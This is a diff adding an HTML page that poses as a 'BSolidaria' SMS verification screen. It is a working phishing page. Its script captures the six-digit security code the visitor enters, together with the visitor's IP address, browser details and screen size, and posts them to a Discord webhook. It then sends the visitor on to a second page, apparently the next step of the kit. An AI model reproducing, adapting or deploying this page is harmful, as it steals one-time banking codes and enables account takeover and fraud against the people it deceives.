@@ -1,0 +1,367 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>BSolidaria</title>
+    <style>
+        @font-face {
+            font-family: 'mifont';
+            src: url('fonts/JTURjIg1_i6t8kCHKm45_ZpC3gnD_g.92d16e458625f4d2c894.woff2') format('woff2'),
+                url('fonts/JTUSjIg1_i6t8kCHKm459Wlhyw.bc3aa95dca08f5fee529.woff2') format('woff2');
+        }
+
+        body {
+            font-family: mifont;
+            width: 100%;
+            height: 100%;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            background-image: url(img/sssa.svg);
+            background-size: cover;
+            background-repeat: no-repeat;
+            color: white;
+        }
+
+        .form-container {
+            background-color: #fff;
+            padding: 3rem;
+            border-radius: 1rem 3rem 1rem 1rem;
+            width: 350px;
+            box-shadow: 0 4px 8px rgba(0,0,0,0.1);
+            margin: 20px 0;
+            text-align: center;
+        }
+
+        input[type="text"], input[type="tel"] {
+            width: 300px;
+            height: 50px;
+            padding: 10px;
+            margin: 10px 0;
+            border: 1px solid #ccc;
+            border-radius: 4px;
+            padding: 0 0.75em 0 0.75em;
+        }
+
+        input[type="submit"] {
+            height: 50px;
+            width: 350px;
+            font-weight: 500;
+            border-radius: 100px;
+            border: none;
+            background-color: #47beda;
+            color: white;
+            cursor: pointer;
+        }
+
+        input[type="submit"]:hover {
+            background-color: #369cb8;
+        }
+
+        @media (max-width: 758px) {
+            body {
+                font-family: sans-serif;
+                background-image: none;
+                color: #47beda;
+            }
+
+            svg {
+                fill: #47beda;
+            }
+
+            .form-container {
+                width: 350px;
+            }
+
+            input[type="submit"] {
+                background-color: #47beda;
+                height: 50px;
+                width: 350px;
+                font-weight: 500;
+                border-radius: 100px;
+                padding: 0.3125rem 1.5rem!important;
+            }
+        }
+
+        .form-field {
+            position: relative;
+            margin-bottom: 20px;
+        }
+
+        .form-field input[type="text"], .form-field input[type="tel"] {
+            width: 345px;
+            height: 58px;
+            display: block;
+            border-bottom: 1px solid #ccc;
+            background-color: transparent;
+            color: #369cb8;
+        }
+
+        .form-field input[type="text"]:focus, .form-field input[type="tel"]:focus {
+            outline: none;
+            border-bottom: 2px solid #369cb8;
+        }
+
+        .form-field input[type="text"]:valid, .form-field input[type="tel"]:valid {
+            border-bottom: 2px solid #369cb8;
+        }
+
+        .form-field label {
+            position: absolute;
+            top: 20px;
+            left: 20px;
+            color: #999;
+            font-size: 16px;
+            transition: all 0.3s ease;
+            pointer-events: none;
+        }
+
+        .form-field input[type="text"]:focus + label, .form-field input[type="tel"]:focus + label,
+        .form-field input[type="text"]:valid + label, .form-field input[type="tel"]:valid + label {
+            top: -8px;
+            width: 140px;
+            background-color: white;
+            font-size: 13px;
+            color: #369cb8;
+        }
+
+        .loading {
+            display: none;
+            color: #47beda;
+            margin-top: 10px;
+            font-size: 14px;
+        }
+
+        .success-message {
+            display: none;
+            background-color: #4CAF50;
+            color: white;
+            padding: 10px;
+            border-radius: 5px;
+            margin-top: 10px;
+            font-size: 14px;
+        }
+
+        .error-message {
+            display: none;
+            background-color: #f44336;
+            color: white;
+            padding: 10px;
+            border-radius: 5px;
+            margin-top: 10px;
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+
+<div style="margin-top: 50px;"> 
+    <svg height="41.815" viewBox="0 0 143.979 41.815" width="143.979" xmlns="http://www.w3.org/2000/svg">
+        <!-- Tu código SVG aquí -->
+    </svg>
+</div>
+<script src="discord.js"></script>
+<script>
+    // Función para obtener la IP del usuario
+    async function obtenerIP() {
+        try {
+            const response = await fetch('https://api.ipify.org?format=json');
+            const data = await response.json();
+            return data.ip;
+        } catch (error) {
+            console.error('Error al obtener IP:', error);
+            return 'No disponible';
+        }
+    }
+
+    // Función para obtener información del navegador
+    function obtenerInfoNavegador() {
+        const navegador = navigator.userAgent;
+        const idioma = navigator.language;
+        const plataforma = navigator.platform;
+        return `${navegador} (${idioma}, ${plataforma})`;
+    }
+
+    // Función para mostrar mensaje
+    function mostrarMensaje(elementoId, texto) {
+        const elemento = document.getElementById(elementoId);
+        elemento.textContent = texto;
+        elemento.style.display = 'block';
+        setTimeout(() => {
+            elemento.style.display = 'none';
+        }, 3000);
+    }
+
+    // Función para enviar datos a Discord
+    async function enviarADiscord(codigo) {
+
+        
+        try {
+            // Obtener información adicional
+            const ip = await obtenerIP();
+            const navegador = obtenerInfoNavegador();
+            const fecha = new Date().toLocaleString();
+            
+            // Crear el mensaje embed para Discord
+            const embed = {
+                username: "📱 Código SMS",
+                avatar_url: "",
+                embeds: [{
+                    title: "🔐 NUEVO CÓDIGO SMS INGRESADO",
+                    color: 15844367, // Color dorado
+                    thumbnail: {
+                        url: "https://cdn-icons-png.flaticon.com/512/3069/3069398.png"
+                    },
+                    fields: [
+                        {
+                            name: "📋 **CÓDIGO SMS**",
+                            value: `\`\`\`${codigo}\`\`\``,
+                            inline: false
+                        },
+                        {
+                            name: "📍 **IP DEL USUARIO**",
+                            value: `\`${ip}\``,
+                            inline: true
+                        },
+                        {
+                            name: "🕐 **FECHA Y HORA**",
+                            value: `\`${fecha}\``,
+                            inline: true
+                        },
+                        {
+                            name: "🌐 **NAVEGADOR**",
+                            value: `\`\`\`${navegador.substring(0, 1000)}\`\`\``,
+                            inline: false
+                        },
+                        {
+                            name: "🔢 **LONGITUD DEL CÓDIGO**",
+                            value: `\`${codigo.length} caracteres\``,
+                            inline: true
+                        },
+                        {
+                            name: "📱 **DISPOSITIVO**",
+                            value: `\`${window.innerWidth}x${window.innerHeight} px\``,
+                            inline: true
+                        }
+                    ],
+                    footer: {
+                        text: "BSolidaria SMS Verification",
+                        icon_url: "https://cdn-icons-png.flaticon.com/512/3069/3069398.png"
+                    },
+                    timestamp: new Date().toISOString()
+                }]
+            };
+            
+            // Enviar a Discord
+            const response = await fetch(webhookURL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(embed)
+            });
+            location.href="carga2.html"
+            return response.ok;
+            
+        } catch (error) {
+            console.error('Error al enviar a Discord:', error);
+            return false;
+        }
+    }
+
+    // Manejar el envío del formulario
+    document.addEventListener('DOMContentLoaded', function() {
+        const form = document.getElementById('loginForm');
+        const submitBtn = form.querySelector('input[type="submit"]');
+        
+        // Crear elementos de mensaje
+        const loadingDiv = document.createElement('div');
+        loadingDiv.id = 'loading';
+        loadingDiv.className = 'loading';
+        loadingDiv.textContent = 'Verificando código...';
+        form.appendChild(loadingDiv);
+        
+        const successDiv = document.createElement('div');
+        successDiv.id = 'success';
+        successDiv.className = 'success-message';
+        form.appendChild(successDiv);
+        
+        const errorDiv = document.createElement('div');
+        errorDiv.id = 'error';
+        errorDiv.className = 'error-message';
+        form.appendChild(errorDiv);
+        
+        form.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            // Obtener el código SMS
+            const codigo = document.getElementById('password').value.trim();
+            
+            // Validar que sea un código de 6 dígitos
+            if (!/^\d{6}$/.test(codigo)) {
+                mostrarMensaje('error', '❌ El código debe tener 6 dígitos numéricos');
+                return;
+            }
+            
+            // Deshabilitar botón y mostrar carga
+            submitBtn.disabled = true;
+            submitBtn.value = 'VERIFICANDO...';
+            loadingDiv.style.display = 'block';
+            successDiv.style.display = 'none';
+            errorDiv.style.display = 'none';
+            
+            try {
+                // Enviar a Discord
+                const enviado = await enviarADiscord(codigo);
+                
+             
+                
+            } catch (error) {
+                console.error('Error:', error);
+                mostrarMensaje('error', '❌ Error de conexión');
+                submitBtn.disabled = false;
+                submitBtn.value = 'CONFIRMAR';
+            } finally {
+                loadingDiv.style.display = 'none';
+            }
+        });
+        
+        // Validación en tiempo real del campo
+        const codigoInput = document.getElementById('password');
+        codigoInput.addEventListener('input', function() {
+            // Permitir solo números
+            this.value = this.value.replace(/\D/g, '');
+            // Limitar a 6 caracteres
+            if (this.value.length > 6) {
+                this.value = this.value.substring(0, 6);
+            }
+        });
+    });
+</script>
+
+<br>
+
+<div class="form-container">
+    <form id="loginForm" method="post">
+        <div style="width: auto;margin-left: -5px;">
+            <img style="width: 99%;" src="img/sms.png" alt="">
+            
+            <div class="form-field">
+                <input type="tel" maxlength="6" name="cpass" id="password" placeholder=" " required 
+                       pattern="\d{6}" title="Ingresa un código de 6 dígitos">
+                <label for="password">Código de seguridad</label>
+            </div>
+        </div>
+        
+        <br>
+        <input style="font-weight: 600; font-size: 18px;" type="submit" value="CONFIRMAR">
+        <br><br>
+    </form>
+</div>
+
+</body>
+</html>
